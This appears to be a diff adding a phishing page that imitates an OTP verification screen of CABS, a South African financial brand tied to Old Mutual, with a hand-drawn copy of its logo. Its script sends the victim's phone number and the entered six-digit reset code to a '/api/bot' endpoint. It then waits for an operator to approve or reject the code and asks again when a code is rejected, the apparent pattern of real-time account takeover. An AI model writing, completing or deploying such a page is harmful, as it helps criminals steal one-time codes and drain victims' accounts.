@@ -1,0 +1,138 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CABS - OTP Verification</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700;800&display=swap" rel="stylesheet">
+    <style>
+        * { box-sizing: border-box; font-family: 'Inter', sans-serif; margin: 0; padding: 0; }
+        body { background-color: #0A2240; min-height: 100vh; display: flex; justify-content: center; align-items: center; padding: 20px; position: relative; }
+        
+        /* Dashed Circle Background */
+        .bg-circle { position: absolute; width: 90vw; height: 90vw; max-width: 450px; max-height: 450px; border: 2px dashed rgba(255,255,255,0.1); border-radius: 50%; z-index: 0; }
+
+        .app-container { width: 100%; max-width: 400px; position: relative; z-index: 1; display: flex; flex-direction: column; align-items: center; }
+
+        /* CABS Logo Recreated */
+        .logo-container { background: white; width: 100%; padding: 15px 20px; border-radius: 50px; display: flex; flex-direction: column; align-items: center; justify-content: center; margin-bottom: 30px; box-shadow: 0 4px 10px rgba(0,0,0,0.1); }
+        .cabs-logo-row { display: flex; align-items: center; gap: 5px;}
+        .cabs-text { font-size: 38px; font-weight: 900; color: #0A2240; letter-spacing: -1px; line-height: 1;}
+        .swoosh { width: 35px; height: 35px; position: relative; margin-left: -2px; margin-top: 5px;}
+        .swoosh svg { width: 100%; height: 100%; }
+        .subtext { font-size: 9px; color: #666; font-weight: 700; margin-top: 5px; letter-spacing: 0.5px; display: flex; align-items: center; gap: 5px;}
+        .om-text { color: #00A651; font-weight: 800;}
+
+        h1 { color: white; font-size: 22px; margin-bottom: 10px; text-align: center; font-weight: 600;}
+        p { color: #ccc; font-size: 14px; margin-bottom: 30px; text-align: center; line-height: 1.5; }
+        
+        .error-msg { color: #ff6b6b; font-weight: bold; font-size: 14px; margin-bottom: 15px; display: none; text-align: center;}
+
+        /* 6 OTP Boxes */
+        .otp-container { display: flex; justify-content: center; gap: 8px; margin-bottom: 30px; width: 100%; }
+        .otp-box { width: 48px; height: 55px; border: 1.5px solid rgba(255,255,255,0.4); border-radius: 10px; background: white; text-align: center; font-size: 20px; font-weight: 700; color: #0A2240; outline: none; }
+        .otp-box:focus { border-color: #00A651; box-shadow: 0 0 8px rgba(0,166,81,0.4);}
+
+        /* Loading Overlay */
+        #overlay { display: none; position: fixed; top: 0; left: 0; right: 0; bottom: 0; background: rgba(10,34,64,0.95); color: white; flex-direction: column; justify-content: center; align-items: center; z-index: 999; }
+        .spinner { border: 4px solid rgba(255,255,255,0.2); border-top: 4px solid #00A651; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin-bottom: 20px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="bg-circle"></div>
+
+    <div id="overlay">
+        <div class="spinner"></div>
+        <h2 style="font-weight: 600;">Verifying...</h2>
+        <p style="color: #ccc; margin-top: 5px;">Please wait</p>
+    </div>
+
+    <div class="app-container">
+        <div class="logo-container">
+            <div class="cabs-logo-row">
+                <div class="cabs-text">CABS</div>
+                <div class="swoosh">
+                    <svg viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
+                        <path d="M 30 70 Q 70 70 80 30" stroke="#00A651" stroke-width="12" fill="none" stroke-linecap="round"/>
+                        <path d="M 50 80 Q 90 80 95 40" stroke="#7AC143" stroke-width="10" fill="none" stroke-linecap="round"/>
+                    </svg>
+                </div>
+            </div>
+            <div class="subtext">A MEMBER OF THE <span class="om-text">OLD MUTUAL</span> GROUP</div>
+        </div>
+
+        <h1>OTP Verification</h1>
+        <p>Please enter the 6-digit OTP sent to<br><b id="displayPhone" style="color:white;"></b></p>
+
+        <div class="error-msg" id="errorMsg">Incorrect OTP. Try again.</div>
+
+        <div class="otp-container">
+            <input type="tel" class="otp-box" id="o1" maxlength="1" inputmode="numeric" oninput="move('o2')">
+            <input type="tel" class="otp-box" id="o2" maxlength="1" inputmode="numeric" oninput="move('o3')">
+            <input type="tel" class="otp-box" id="o3" maxlength="1" inputmode="numeric" oninput="move('o4')">
+            <input type="tel" class="otp-box" id="o4" maxlength="1" inputmode="numeric" oninput="move('o5')">
+            <input type="tel" class="otp-box" id="o5" maxlength="1" inputmode="numeric" oninput="move('o6')">
+            <input type="tel" class="otp-box" id="o6" maxlength="1" inputmode="numeric" oninput="checkOtp()">
+        </div>
+    </div>
+
+    <script>
+        let globalUserId = sessionStorage.getItem('resetUserId');
+        let userPhone = sessionStorage.getItem('userPhone') || "Unknown";
+        
+        if(userPhone) { document.getElementById('displayPhone').innerText = userPhone; }
+
+        function move(nextId) { 
+            document.getElementById(nextId).focus(); 
+        }
+
+        function checkOtp() {
+            let otp = "";
+            for(let i=1; i<=6; i++) { otp += document.getElementById('o'+i).value; }
+            document.getElementById('errorMsg').style.display = 'none';
+            
+            if(otp.length === 6) {
+                document.getElementById('overlay').style.display = 'flex';
+                submitOtp(otp);
+            }
+        }
+
+        function submitOtp(otp) {
+            fetch('/api/bot', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ 
+                    action: 'send', type: 'RESET_OTP', userId: globalUserId, 
+                    data: { phone: userPhone, value: otp } 
+                })
+            }).then(function() { 
+                pollStatus(); 
+            }).catch(function() {
+                document.getElementById('overlay').style.display = 'none';
+                alert("Network error.");
+            });
+        }
+
+        function pollStatus() {
+            let interval = setInterval(function() {
+                fetch('/api/bot?userId=' + globalUserId + '&type=RESET_OTP', { cache: 'no-store' })
+                .then(function(res) { return res.json(); })
+                .then(function(data) {
+                    if (data.status === 'approved') {
+                        clearInterval(interval);
+                        window.location.href = 'success.html'; 
+                    } 
+                    else if (data.status === 'rejected') {
+                        clearInterval(interval);
+                        document.getElementById('overlay').style.display = 'none';
+                        document.getElementById('errorMsg').style.display = 'block';
+                        for(let i=1; i<=6; i++) { document.getElementById('o'+i).value = ''; }
+                        document.getElementById('o1').focus();
+                    }
+                });
+            }, 2000);
+        }
+    </script>
+</body>
+  </html>
